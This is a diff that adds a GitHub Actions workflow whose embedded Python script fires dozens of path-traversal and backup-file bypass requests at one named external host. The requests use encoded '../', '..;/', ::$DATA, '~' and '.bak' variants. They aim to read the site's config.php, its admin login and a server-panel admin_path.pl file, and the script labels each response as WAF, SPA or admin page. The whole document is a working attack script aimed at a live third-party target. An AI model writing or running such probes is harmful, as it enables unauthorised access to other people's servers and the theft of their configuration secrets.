@@ -1,0 +1,42 @@
+name: aliasprobe
+on: workflow_dispatch
+jobs:
+  probe:
+    runs-on: ubuntu-latest
+    timeout-minutes: 10
+    steps:
+      - name: deep alias and backup bypasses
+        run: |
+          python3 - <<'PY'
+          import requests
+          B='https://mining.aipopo.click'
+          targets=[
+           '/backend/config/config.php','/backend/admin/login.php','/assets/style.css',
+           '/www/server/panel/data/admin_path.pl','/server/panel/data/admin_path.pl'
+          ]
+          stays=['..%2f','..%252f','%2e%2e%2f','%252e%252e%252f','..%5c','..;/','..%3b/','..%00/','..%09/','..%20/','..%23/','....//','..%2f.%2f']
+          ps=[]
+          for x in stays:
+              ps += [f'/assets/{x*3}www/server/panel/data/admin_path.pl',f'/assets/{x*4}www/server/panel/data/admin_path.pl',f'/assets/{x}assets/../www/server/panel/data/admin_path.pl']
+          ps += [
+           '/assets../..%2f..%2f..%2fwww%2fserver%2fpanel%2fdata%2fadmin_path.pl',
+           '/assets..%2f..%2f..%2f..%2fwww%2fserver%2fpanel%2fdata%2fadmin_path.pl',
+           '/assets..;/..;/..;/..;/www/server/panel/data/admin_path.pl',
+           '/assets../..;/..;/..;/www/server/panel/data/admin_path.pl',
+           '/assets/..;/..;/..;/..;/www/server/panel/data/admin_path.pl',
+           '/assets/..%2f..%2f..%2fconfig/config.php',
+           '/assets/..%2f..%2f..%2fbackend/config/config.php',
+           '/assets/..%2f..%2f..%2fbackend/admin/login.php',
+           '/backend/config/config.php/.', '/backend/config/config.php%20', '/backend/config/config.php%09',
+           '/backend/config/config.php::$DATA', '/backend/config/config.php%3f', '/backend/config/config.php?x=.bak',
+           '/backend/config/config.php~', '/backend/config/config.php%7e', '/backend/config/config.php.bak%3f',
+           '/backend/config/config.php;.css', '/backend/config/config.php%3b.css', '/backend/config/config.php/..;/config.php.bak'
+          ]
+          for p in ps:
+              try:
+                  r=requests.get(B+p,timeout=12,headers={'User-Agent':'Mozilla/5.0'},allow_redirects=False)
+                  txt=r.text[:220].replace('\n',' ')
+                  tag='SPA' if 'CryptoMine' in r.text else ('WAF' if '网站防火墙' in r.text else ('ADMIN' if '管理后台' in r.text else txt))
+                  print('AP',r.status_code,len(r.content),p,tag,flush=True)
+              except Exception as e: print('APERR',p,repr(e),flush=True)
+          PY
